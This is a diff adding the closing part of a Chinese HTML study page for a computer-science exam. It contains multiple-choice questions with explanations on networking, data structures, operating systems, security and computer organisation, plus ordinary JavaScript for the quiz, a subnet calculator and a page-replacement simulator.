+            <button class="q-opt" data-val="A">A. SCTP</button>
+            <button class="q-opt" data-val="B">B. WebSocket over TCP</button>
+            <button class="q-opt" data-val="C">C. 基于 UDP 的 QUIC 协议</button>
+            <button class="q-opt" data-val="D">D. ICMP</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 C。</strong>HTTP/3 底层改用基于 UDP 的 <strong>QUIC</strong> 协议，将可靠传输与 TLS 1.3 加密内置于 QUIC，各流独立不互相阻塞。</div>
+        </div>
+        <div class="q-item final-q" data-qid="f4" data-ans="D">
+          <div class="q-stem">4. （数据结构）入栈序列为 <code>1, 2, 3, 4</code>，下列哪个出栈序列是<strong>不可能</strong>出现的？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 1, 2, 3, 4</button>
+            <button class="q-opt" data-val="B">B. 4, 3, 2, 1</button>
+            <button class="q-opt" data-val="C">C. 2, 4, 3, 1</button>
+            <button class="q-opt" data-val="D">D. 3, 1, 4, 2</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 D。</strong><code>3</code> 后面比它小的 <code>1</code> 和 <code>2</code> 必须是 <code>2</code> 先出、<code>1</code> 后出（逆序），D 中 <code>1</code> 排在 <code>2</code> 前面违背栈 LIFO 原则！</div>
+        </div>
+        <div class="q-item final-q" data-qid="f5" data-ans="B">
+          <div class="q-stem">5. （数据结构）给权值集合 <code>{1, 2, 4, 5}</code> 构造哈夫曼树，其带权路径长度（WPL）为？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 20</button>
+            <button class="q-opt" data-val="B">B. 22</button>
+            <button class="q-opt" data-val="C">C. 24</button>
+            <button class="q-opt" data-val="D">D. 18</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 B。</strong>合并步骤：<code>1+2=3</code> → 剩 <code>{3,4,5}</code> → <code>3+4=7</code> → 剩 <code>{5,7}</code> → <code>5+7=12</code>；WPL = 所有非叶节点之和 = <code>3 + 7 + 12 = 22</code>！</div>
+        </div>
+        <div class="q-item final-q" data-qid="f6" data-ans="A">
+          <div class="q-stem">6. （数据结构）同时满足“最坏时间复杂度 O(n log n)”且“算法稳定”的内部比较排序算法是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 二路归并排序</button>
+            <button class="q-opt" data-val="B">B. 快速排序</button>
+            <button class="q-opt" data-val="C">C. 堆排序</button>
+            <button class="q-opt" data-val="D">D. 希尔排序</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 A。</strong>堆排最坏 O(n log n) 但不稳定；快排最坏 O(n²) 且不稳定；唯有<strong>归并排序</strong>兼得最坏 O(n log n) 与稳定！</div>
+        </div>
+        <div class="q-item final-q" data-qid="f7" data-ans="C">
+          <div class="q-stem">7. （OS）在操作系统中，关于“进程”与“线程”的本质区别，准确表述是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 进程是调度的基本单位，线程是资源分配的基本单位</button>
+            <button class="q-opt" data-val="B">B. 同一进程内的多个线程各自拥有完全独立的堆内存和打开文件表</button>
+            <button class="q-opt" data-val="C">C. 进程是资源分配的基本单位，线程是 CPU 调度的基本单位，同进程线程共享堆与代码段、独享各自栈与寄存器</button>
+            <button class="q-opt" data-val="D">D. 线程切换必须刷新整个页表和 TLB，开销大于进程切换</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 C。</strong>核心必背定义：进程管资源分配、线程管 CPU 调度，同进程线程共享地址空间（堆/代码/文件）仅私有栈与寄存器上下文。</div>
+        </div>
+        <div class="q-item final-q" data-qid="f8" data-ans="B">
+          <div class="q-stem">8. （OS）下列死锁预防措施中，通过给所有资源统一编号并规定进程必须按编号递增顺序申请资源，它破坏的是死锁的哪个必要条件？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 互斥条件</button>
+            <button class="q-opt" data-val="B">B. 循环等待条件</button>
+            <button class="q-opt" data-val="C">C. 不可剥夺条件</button>
+            <button class="q-opt" data-val="D">D. 占有并等待条件</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 B。</strong>资源有序分配法（就像数据库转账按账户 ID 升序加锁）专门用来彻底打破环形等待链——即<strong>循环等待条件</strong>！</div>
+        </div>
+        <div class="q-item final-q" data-qid="f9" data-ans="D">
+          <div class="q-stem">9. （OS）分页存储管理与分段存储管理的核心区别中，下列说法<strong>错误</strong>的是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 页大小固定由系统决定，段长不固定由程序逻辑决定</button>
+            <button class="q-opt" data-val="B">B. 分页地址空间是一维的，分段地址空间是二维的（段号+段内偏移）</button>
+            <button class="q-opt" data-val="C">C. 分段更便于实现代码与数据的逻辑共享与权限保护</button>
+            <button class="q-opt" data-val="D">D. 基本分页会产生严重的外部碎片，而基本分段只有内部碎片</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 D（说反了！）。</strong>基本分页只有<strong>页内碎片（内部碎片）</strong>无外部碎片；基本分段因为段长不一，会产生<strong>外部碎片</strong>！</div>
+        </div>
+        <div class="q-item final-q" data-qid="f10" data-ans="A">
+          <div class="q-stem">10. （信息安全）以下哪项技术是<strong>从根本上彻底防御 SQL 注入攻击</strong>的首选开发规范？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 使用参数化查询 / 预编译语句（PreparedStatement）</button>
+            <button class="q-opt" data-val="B">B. 仅在前端 JavaScript 用正则过滤单引号</button>
+            <button class="q-opt" data-val="C">C. 给 Cookie 加上 HttpOnly 属性</button>
+            <button class="q-opt" data-val="D">D. 把 HTTP 升级成 HTTPS</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 A。</strong>前端过滤极易被 curl 绕过（B错）；HTTPS 只加密传输管道，照样把 SQL 注入语句原封不动送到后端（D错）；唯有<strong>参数化预编译</strong>把指令与数据彻底隔离！</div>
+        </div>
+        <div class="q-item final-q" data-qid="f11" data-ans="C">
+          <div class="q-stem">11. （信息安全）在国密算法体系中，<strong>不需要申请传统 CA 数字证书</strong>、直接以用户身份标识（如手机号/机构代码）作为公钥的是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. SM2</button>
+            <button class="q-opt" data-val="B">B. SM4</button>
+            <button class="q-opt" data-val="C">C. SM9（标识密码算法）</button>
+            <button class="q-opt" data-val="D">D. SM3</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 C。</strong><strong>SM9</strong> 是基于标识的密码算法（IBC），免去了复杂的 PKI/CA 证书分发体系。</div>
+        </div>
+        <div class="q-item final-q" data-qid="f12" data-ans="B">
+          <div class="q-stem">12. （信息安全）等保 2.0 核心技术安全框架“一个中心、三重防护”中，“一个中心”指的是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 数据中心</button>
+            <button class="q-opt" data-val="B">B. 安全管理中心</button>
+            <button class="q-opt" data-val="C">C. 清算中心</button>
+            <button class="q-opt" data-val="D">D. 密钥托管中心</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 B。</strong>等保 2.0 必背：<strong>安全管理中心</strong> + 安全通信网络 / 安全区域边界 / 安全计算环境。</div>
+        </div>
+        <div class="q-item final-q" data-qid="f13" data-ans="D">
+          <div class="q-stem">13. （计组）采用双符号位（变形补码）进行定点加减运算时，运算结果出现溢出对应的双符号位是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 00 或 11</button>
+            <button class="q-opt" data-val="B">B. 仅 00</button>
+            <button class="q-opt" data-val="C">C. 仅 11</button>
+            <button class="q-opt" data-val="D">D. 01（正溢出）或 10（负溢出）</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 D。</strong>双符号位相同（00 正 / 11 负）表示正常不溢出；只要两位不同（01 正溢、10 负溢）就发生了溢出！</div>
+        </div>
+        <div class="q-item final-q" data-qid="f14" data-ans="A">
+          <div class="q-stem">14. （计组）某 4 级流水线各段耗时分别为 2ns、3ns、5ns、2ns，连续执行 20 条指令所需的总时间是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 107 ns</button>
+            <button class="q-opt" data-val="B">B. 100 ns</button>
+            <button class="q-opt" data-val="C">C. 240 ns</button>
+            <button class="q-opt" data-val="D">D. 112 ns</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 A。</strong>最慢段 <code>Δt = 5ns</code>，总时间 = <code>(2+3+5+2) + (20-1)×5 = 12 + 95 = 107 ns</code>！</div>
+        </div>
+        <div class="q-item final-q" data-qid="f15" data-ans="C">
+          <div class="q-stem">15. （计组）关于 DMA（直接存储器访问）方式与程序中断方式的对比，正确的是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. DMA 每传送 1 个字节就向 CPU 发一次中断</button>
+            <button class="q-opt" data-val="B">B. DMA 传送数据必须经过 CPU 内部通用寄存器中转</button>
+            <button class="q-opt" data-val="C">C. DMA 控制器直接在外设与主存之间成块传送数据，一整块传完才向 CPU 发一次中断</button>
+            <button class="q-opt" data-val="D">D. DMA 仅适用于键盘、鼠标等极低速字符设备</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 C。</strong>DMA 通过周期窃取直接完成高速块设备（磁盘/网卡）与内存间整块数据搬运，彻底解放 CPU！</div>
+        </div>
+      </div>
+    </section>
+
+  </div>
+</main>
+
+<button id="back-top" type="button" title="回到顶部" onclick="window.scrollTo({top:0,behavior:'smooth'})">↑</button>
+
+<script>
+const KEY_L = "pboc_cs_lessons_v1";
+const KEY_Q = "pboc_cs_quiz_v1";
+const KEY_THEME = "pboc2027_theme_v1";
+const KEY_SIZE = "pboc2027_size_v1";
+
+function loadObj(k) { try { return JSON.parse(localStorage.getItem(k)) || {}; } catch { return {}; } }
+function saveObj(k, v) { try { localStorage.setItem(k, JSON.stringify(v)); } catch {} }
+
+// 1. Lesson progress
+const lDone = loadObj(KEY_L);
+function syncLessons() {
+  const btns = document.querySelectorAll(".done-btn[data-lesson]");
+  let cnt = 0;
+  btns.forEach(b => {
+    const id = b.dataset.lesson;
+    const ok = !!lDone[id];
+    b.classList.toggle("is-done", ok);
+    b.textContent = ok ? "✓ 已学完" : "标记学完";
+    const nav = document.querySelector(`.toc-item[data-lesson="${id}"]`);
+    if (nav) {
+      nav.classList.toggle("done", ok);
+      const badge = nav.querySelector(".toc-badge");
+      if (badge) {
+        if (!badge.dataset.orig) badge.dataset.orig = badge.textContent;
+        badge.textContent = ok ? "✓ 完成" : badge.dataset.orig;
+      }
+    }
+    if (ok) cnt++;
+  });
+  document.getElementById("lesson-chip").textContent = `📚 进度 ${cnt}/${btns.length} 课`;
+}
+window.toggleLesson = function(id) { lDone[id] = !lDone[id]; saveObj(KEY_L, lDone); syncLessons(); };
+syncLessons();
+
+// 2. Interactive Subnet Calculator
+window.runSubnet = function(preset) {
+  const inp = document.getElementById("subnet-in");
+  if (preset) inp.value = preset;
+  const raw = inp.value.trim();
+  const out = document.getElementById("subnet-out");
+  const m = raw.match(/^(\d{1,3})\.(\d{1,3})\.(\d{1,3})\.(\d{1,3})\/(\d{1,2})$/);
+  if (!m) {
+    out.innerHTML = `<div class="box box-exam" style="margin:0">格式错误，请输入如 <code>192.168.10.138/26</code></div>`;
+    return;
+  }
+  const octs = [1,2,3,4].map(i => parseInt(m[i], 10));
+  const prefix = parseInt(m[5], 10);
+  if (octs.some(x => x > 255) || prefix < 8 || prefix > 30) {
+    out.innerHTML = `<div class="box box-exam" style="margin:0">IP 每段需 0~255，前缀请填 /8 ~ /30 之间</div>`;
+    return;
+  }
+  const maskInt = (0xffffffff << (32 - prefix)) >>> 0;
+  const ipInt = (((octs[0]<<24)|(octs[1]<<16)|(octs[2]<<8)|octs[3]) >>> 0);
+  const netInt = (ipInt & maskInt) >>> 0;
+  const bcInt = (netInt | (~maskInt >>> 0)) >>> 0;
+  const toIp = n => [(n>>>24)&255, (n>>>16)&255, (n>>>8)&255, n&255].join(".");
+  const maskOcts = [(maskInt>>>24)&255, (maskInt>>>16)&255, (maskInt>>>8)&255, maskInt&255];
+  const hostBits = 32 - prefix;
+  const usable = Math.pow(2, hostBits) - 2;
+  const chIdx = prefix < 16 ? 1 : (prefix < 24 ? 2 : 3);
+  const step = 256 - maskOcts[chIdx];
+  const netStartOct = Math.floor(octs[chIdx] / step) * step;
+
+  out.innerHTML = `
+    <div class="box box-good" style="margin:0">
+      <div style="font-weight:700;margin-bottom:6px">✅ 逐步手算过程（${raw}）：</div>
+      <ol style="margin:0 0 8px">
+        <li><strong>算子网掩码</strong>：前 ${prefix} 位全 1、后 ${hostBits} 位全 0 → <code>${maskOcts.join(".")}</code>（变化在第 <strong>${chIdx+1}</strong> 字节，掩码值 = <code>${maskOcts[chIdx]}</code>）；</li>
+        <li><strong>算步长（块大小）</strong>：<code>256 - ${maskOcts[chIdx]} = <strong>${step}</strong></code>；</li>
+        <li><strong>定位区间</strong>：IP 第 ${chIdx+1} 字节是 <code>${octs[chIdx]}</code>，落在 <code>[${netStartOct}, ${netStartOct + step - 1}]</code> 区间内！</li>
+      </ol>
+      <div class="table-wrap" style="margin:0"><table>
+        <thead><tr><th>网络地址（头）</th><th>广播地址（尾）</th><th>可用主机 IP 范围</th><th>可用主机数 (2<sup>${hostBits}</sup>-2)</th></tr></thead>
+        <tbody><tr class="hl-row"><td><code>${toIp(netInt)}</code></td><td><code>${toIp(bcInt)}</code></td><td><code>${toIp(netInt+1)} ~ ${toIp(bcInt-1)}</code></td><td><strong>${usable} 台</strong></td></tr></tbody>
+      </table></div>
+    </div>`;
+};
+runSubnet("192.168.10.138/26");
+
+// 3. Interactive Page Replacement Simulator
+function simPages(seq, cap, alg) {
+  let frames = [];
+  let hist = [];
+  let misses = 0;
+  seq.forEach((p, idx) => {
+    const hit = frames.includes(p);
+    let evicted = "-";
+    if (hit) {
+      if (alg === "LRU") {
+        frames = frames.filter(x => x !== p);
+        frames.push(p);
+      }
+    } else {
+      misses++;
+      if (frames.length < cap) {
+        frames.push(p);
+      } else {
+        if (alg === "FIFO" || alg === "LRU") {
+          evicted = frames.shift();
+          frames.push(p);
+        } else if (alg === "OPT") {
+          let farIdx = -1, victimPos = 0;
+          frames.forEach((f, pos) => {
+            const nxt = seq.slice(idx + 1).indexOf(f);
+            const dist = nxt === -1 ? 9999 : nxt;
+            if (dist > farIdx) { farIdx = dist; victimPos = pos; }
+          });
+          evicted = frames[victimPos];
+          frames[victimPos] = p;
+        }
+      }
+    }
+    hist.push({ step: idx + 1, p, hit, evicted, frames: [...frames] });
+  });
+  return { misses, hist };
+}
+
+const SEQ_STD = [7,0,1,2,0,3,0,4,2,3,0,3,2];
+const SEQ_BELADY = [1,2,3,4,1,2,5,1,2,3,4,5];
+
+function renderPageSim(mode) {
+  const desc = document.getElementById("page-desc");
+  const tbl = document.getElementById("page-tbl");
+  if (mode === "BELADY") {
+    const r3 = simPages(SEQ_BELADY, 3, "FIFO");
+    const r4 = simPages(SEQ_BELADY, 4, "FIFO");
+    desc.innerHTML = `<strong>⚡ Belady 异常现场实证（FIFO 专属怪象！）</strong>：序列 <code>1,2,3,4,1,2,5,1,2,3,4,5</code>：<br>• 分配 <strong>3 个物理块</strong> → 缺页 <strong style="color:var(--emerald)">${r3.misses} 次</strong>；<br>• 扩容到 <strong>4 个物理块</strong> → 缺页居然暴涨到 <strong style="color:var(--crimson)">${r4.misses} 次</strong>！（加内存反而更慢，这就是 Belady 异常，LRU/OPT 绝不会发生！）`;
+    let h = `<thead><tr><th>步骤</th><th>访问页</th><th>3块 FIFO 结果</th><th>4块 FIFO 结果</th></tr></thead><tbody>`;
+    for (let i = 0; i < SEQ_BELADY.length; i++) {
+      const a = r3.hist[i], b = r4.hist[i];
+      h += `<tr><td>#${i+1}</td><td><strong>${SEQ_BELADY[i]}</strong></td><td>[${a.frames.join(",")}] ${a.hit ? '<span style="color:var(--emerald)">命中</span>' : '<span style="color:var(--crimson)">缺页(汰'+a.evicted+')</span>'}</td><td>[${b.frames.join(",")}] ${b.hit ? '<span style="color:var(--emerald)">命中</span>' : '<span style="color:var(--crimson)">缺页(汰'+b.evicted+')</span>'}</td></tr>`;
+    }
+    tbl.innerHTML = h + "</tbody>";
+    return;
+  }
+  const r = simPages(SEQ_STD, 3, mode);
+  const tips = {
+    FIFO: `<strong>FIFO（先进先出）</strong>：永远淘汰最早进内存的那一页 → 本序列共缺页 <strong>${r.misses} 次</strong>（置换 ${r.misses-3} 次）。`,
+    LRU: `<strong>LRU（最近最久未使用）</strong>：每次命中都会把该页刷新为最新，缺页时淘汰最久没碰过的页 → 本序列共缺页 <strong>${r.misses} 次</strong>（置换 ${r.misses-3} 次）。`,
+    OPT: `<strong>OPT（最佳置换，理论极限）</strong>：往后偷看未来序列，淘汰以后最晚出现（或永不再出现）的页 → 本序列仅缺页 <strong style="color:var(--emerald)">${r.misses} 次</strong>！`
+  };
+  desc.innerHTML = tips[mode] + ` <small>（访问序列：${SEQ_STD.join(", ")}）</small>`;
+  let h = `<thead><tr><th>步</th><th>访问</th><th>状态</th><th>淘汰页</th><th>当前物理块内容（左老→右新）</th></tr></thead><tbody>`;
+  r.hist.forEach(x => {
+    h += `<tr class="${x.hit ? 'hl-row' : ''}"><td>#${x.step}</td><td><strong>${x.p}</strong></td><td>${x.hit ? '✓ 命中' : '✗ 缺页'}</td><td>${x.evicted}</td><td><code>[${x.frames.join(", ")}]</code></td></tr>`;
+  });
+  tbl.innerHTML = h + "</tbody>";
+}
+document.querySelectorAll("#page-widget .tab-btn").forEach(b => {
+  b.addEventListener("click", () => {
+    document.querySelectorAll("#page-widget .tab-btn").forEach(x => x.classList.remove("active"));
+    b.classList.add("active");
+    renderPageSim(b.dataset.alg);
+  });
+});
+renderPageSim("FIFO");
+
+// 4. Quiz Engine (35 questions)
+const qState = loadObj(KEY_Q);
+const qItems = document.querySelectorAll(".q-item");
+function syncQuiz() {
+  let totalRight = 0, feDone = 0, feRight = 0;
+  qItems.forEach(item => {
+    const qid = item.dataset.qid, ans = item.dataset.ans, chosen = qState[qid];
+    const opts = item.querySelectorAll(".q-opt"), exp = item.querySelector(".q-exp");
+    opts.forEach(o => { o.classList.remove("correct", "wrong"); o.disabled = !!chosen; });
+    if (chosen) {
+      const ok = chosen === ans;
+      if (ok) totalRight++;
+      if (item.classList.contains("final-q")) { feDone++; if (ok) feRight++; }
+      opts.forEach(o => {
+        if (o.dataset.val === ans) o.classList.add("correct");
+        else if (o.dataset.val === chosen && !ok) o.classList.add("wrong");
+      });
+      exp.classList.add("show");
+    } else {
+      exp.classList.remove("show");
+    }
+  });
+  document.getElementById("quiz-chip").textContent = `✅ 答对 ${totalRight}/${qItems.length} 题`;
+  const bar = document.getElementById("fe-bar");
+  if (feDone === 15) {
+    bar.innerHTML = feRight >= 12
+      ? `🎉 <strong>联考高分通关（${feRight}/15 题正确）！</strong>五大计算机基础基本盘已经非常扎实，考场客观题稳稳拿高分！`
+      : `💪 <strong>联考当前答对 ${feRight}/15 题</strong>，重点回看标红错题解析后点右上角「重做联考」再冲一次！`;
+  } else {
+    bar.innerHTML = `<strong>联考进度：</strong>已答 <span id="fe-done">${feDone}</span> / 15 题 · 答对 <span id="fe-right">${feRight}</span> 题`;
+  }
+}
+qItems.forEach(item => {
+  item.querySelectorAll(".q-opt").forEach(btn => {
+    btn.addEventListener("click", () => {
+      qState[item.dataset.qid] = btn.dataset.val;
+      saveObj(KEY_Q, qState);
+      syncQuiz();
+    });
+  });
+});
+window.resetFinalExam = function() {
+  document.querySelectorAll(".final-q").forEach(item => delete qState[item.dataset.qid]);
+  saveObj(KEY_Q, qState);
+  syncQuiz();
+};
+syncQuiz();
+
+// 5. Theme, Font Size, Recite Mode, Drawer, Scroll Spy
+const htmlEl = document.documentElement;
+const themeBtn = document.getElementById("theme-btn");
+function setTheme(t) {
+  htmlEl.dataset.theme = t;
+  themeBtn.innerHTML = t === "dark" ? '☀️ <span class="btn-lbl">浅色</span>' : '🌙 <span class="btn-lbl">暗色</span>';
+  try { localStorage.setItem(KEY_THEME, t); } catch {}
+}
+setTheme(localStorage.getItem(KEY_THEME) || "light");
+themeBtn.addEventListener("click", () => setTheme(htmlEl.dataset.theme === "dark" ? "light" : "dark"));
+
+const sizes = ["sm", "md", "lg"];
+let curSize = localStorage.getItem(KEY_SIZE) || "md";
+htmlEl.dataset.size = curSize;
+document.getElementById("size-btn").addEventListener("click", () => {
+  curSize = sizes[(sizes.indexOf(curSize) + 1) % sizes.length];
+  htmlEl.dataset.size = curSize;
+  try { localStorage.setItem(KEY_SIZE, curSize); } catch {}
+});
+
+const reciteBtn = document.getElementById("recite-btn");
+reciteBtn.addEventListener("click", () => {
+  const on = document.body.classList.toggle("recite-mode");
+  reciteBtn.classList.toggle("active", on);
+  if (!on) document.querySelectorAll("strong.revealed").forEach(el => el.classList.remove("revealed"));
+});
+document.getElementById("content-root").addEventListener("click", e => {
+  if (document.body.classList.contains("recite-mode") && e.target.tagName === "STRONG") {
+    e.target.classList.toggle("revealed");
+  }
+});
+
+const sidebar = document.getElementById("sidebar"), overlay = document.getElementById("overlay");
+document.getElementById("menu-toggle").addEventListener("click", () => {
+  sidebar.classList.toggle("open"); overlay.classList.toggle("open");
+});
+overlay.addEventListener("click", () => { sidebar.classList.remove("open"); overlay.classList.remove("open"); });
+document.querySelectorAll(".toc-item, .toc-sub").forEach(a => {
+  a.addEventListener("click", () => { if (window.innerWidth <= 960) { sidebar.classList.remove("open"); overlay.classList.remove("open"); } });
+});
+
+const progressBar = document.getElementById("read-progress"), backTop = document.getElementById("back-top");
+const sections = Array.from(document.querySelectorAll("section.lesson[id]"));
+const tocItems = Array.from(document.querySelectorAll(".toc-item[data-lesson]"));
+window.addEventListener("scroll", () => {
+  const docH = document.documentElement.scrollHeight - window.innerHeight;
+  progressBar.style.width = (docH > 0 ? Math.min(100, (window.scrollY / docH) * 100) : 0) + "%";
+  backTop.style.display = window.scrollY > 360 ? "flex" : "none";
+  let cur = sections[0] && sections[0].id;
+  for (const s of sections) if (s.getBoundingClientRect().top <= 110) cur = s.id;
+  tocItems.forEach(a => a.classList.toggle("active", a.dataset.lesson === cur));
+});
+
+if ("serviceWorker" in navigator && location.protocol.startsWith("http")) {
+  navigator.serviceWorker.register("./sw.js").catch(() => {});
+}
+</script>
+</body>
+</html>
